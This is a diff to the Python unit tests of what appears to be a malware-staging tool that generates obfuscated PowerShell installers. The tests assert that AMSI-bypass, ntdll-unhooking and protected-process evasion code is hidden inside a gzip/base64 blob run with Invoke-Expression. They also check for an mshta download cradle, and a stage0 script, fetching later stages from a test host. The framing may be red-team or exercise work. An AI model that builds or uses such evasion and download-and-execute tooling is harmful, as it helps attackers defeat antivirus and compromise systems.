@@ -414,7 +414,7 @@ class FacilitatorTests(unittest.TestCase):
                     server._evasion_flags = saved
 
     def test_evasion_plus_difficulty_compose(self):
-        """Evasion header stays outside obfuscated blob in extra-hard mode."""
+        """Extra-hard compresses headers + body together into one blob."""
         with tempfile.TemporaryDirectory() as tmp:
             root = Path(tmp)
             script_dir = root / 'rmm' / 'alpha'
@@ -445,11 +445,17 @@ class FacilitatorTests(unittest.TestCase):
                         with urlopen(req) as response:
                             json.load(response)
                     result = (script_dir / 'install.ps1').read_text()
-                    self.assertIn('msiInit', result)
                     self.assertIn('GZipStream', result)
                     self.assertIn('Invoke-Expression', result)
                     self.assertNotIn('# Comment', result)
                     self.assertNotIn('Invoke-WebRequest', result)
+                    # AMSI header is inside the compressed blob, not visible
+                    self.assertNotIn('msiInit', result)
+                    # Decode the blob and verify AMSI bypass is inside
+                    import re as _re, gzip as _gzip
+                    b64 = ''.join(_re.findall(r"\+='([^']+)'", result))
+                    decoded = _gzip.decompress(base64.b64decode(b64)).decode()
+                    self.assertIn('msiInit', decoded)
                 finally:
                     httpd.shutdown()
                     httpd.server_close()
@@ -876,15 +882,20 @@ class FacilitatorTests(unittest.TestCase):
                             data = json.load(response)
                         self.assertTrue(data['ok'])
                     result = (script_dir / 'install.ps1').read_text()
-                    # Weaponization + evasion headers stay outside the obfuscated blob
-                    self.assertIn('Restore-Ntdll', result)
-                    self.assertIn('Start-ProtectedProcess', result)
-                    self.assertIn('msiInit', result)
+                    # Everything is compressed into one blob
                     self.assertIn('GZipStream', result)
                     self.assertIn('Invoke-Expression', result)
-                    self.assertLess(result.index('Restore-Ntdll'), result.index('GZipStream'))
                     self.assertNotIn('# Comment', result)
                     self.assertNotIn('Invoke-WebRequest', result)
+                    # Headers are inside the compressed blob
+                    self.assertNotIn('Restore-Ntdll', result)
+                    self.assertNotIn('Start-ProtectedProcess', result)
+                    import re as _re, gzip as _gzip
+                    b64 = ''.join(_re.findall(r"\+='([^']+)'", result))
+                    decoded = _gzip.decompress(base64.b64decode(b64)).decode()
+                    self.assertIn('Restore-Ntdll', decoded)
+                    self.assertIn('Start-ProtectedProcess', decoded)
+                    self.assertIn('msiInit', decoded)
                     # LOLBin cradle active; HTA downloads stage0 (evasion is on)
                     html = (root / 'index.html').read_text()
                     self.assertIn('mshta http://test.example.com/ttx/stage1.hta', html)
@@ -977,17 +988,19 @@ class FacilitatorTests(unittest.TestCase):
                     self.assertIn('Invoke-Exp', stage0)
                     self.assertIn('http://test.example.com/ttx/stage1.ps1', stage0)
 
-                    # Script body is compressed (extra-hard), verify via decompression
+                    # Script body + headers compressed together (extra-hard)
                     result = (script_dir / 'install.ps1').read_text()
-                    # Headers stay outside the compressed blob
-                    self.assertIn('Restore-Ntdll', result)
-                    self.assertIn('Start-ProtectedProcess', result)
                     self.assertIn('GZipStream', result)
+                    # Headers are inside the compressed blob
+                    self.assertNotIn('Restore-Ntdll', result)
+                    self.assertNotIn('Start-ProtectedProcess', result)
                     # Extract and decompress the base64 blob
                     b64_chunks = re.findall(r"\+='([^']+)'", result)
                     import gzip
                     blob = base64.b64decode(''.join(b64_chunks))
                     body = gzip.decompress(blob).decode('utf-8')
+                    self.assertIn('Restore-Ntdll', body)
+                    self.assertIn('Start-ProtectedProcess', body)
                     # Should use variable method invocation, not broken .(format)(args)
                     self.assertIn('$_wc.$_df(', body)
                     self.assertNotIn(").('", body)
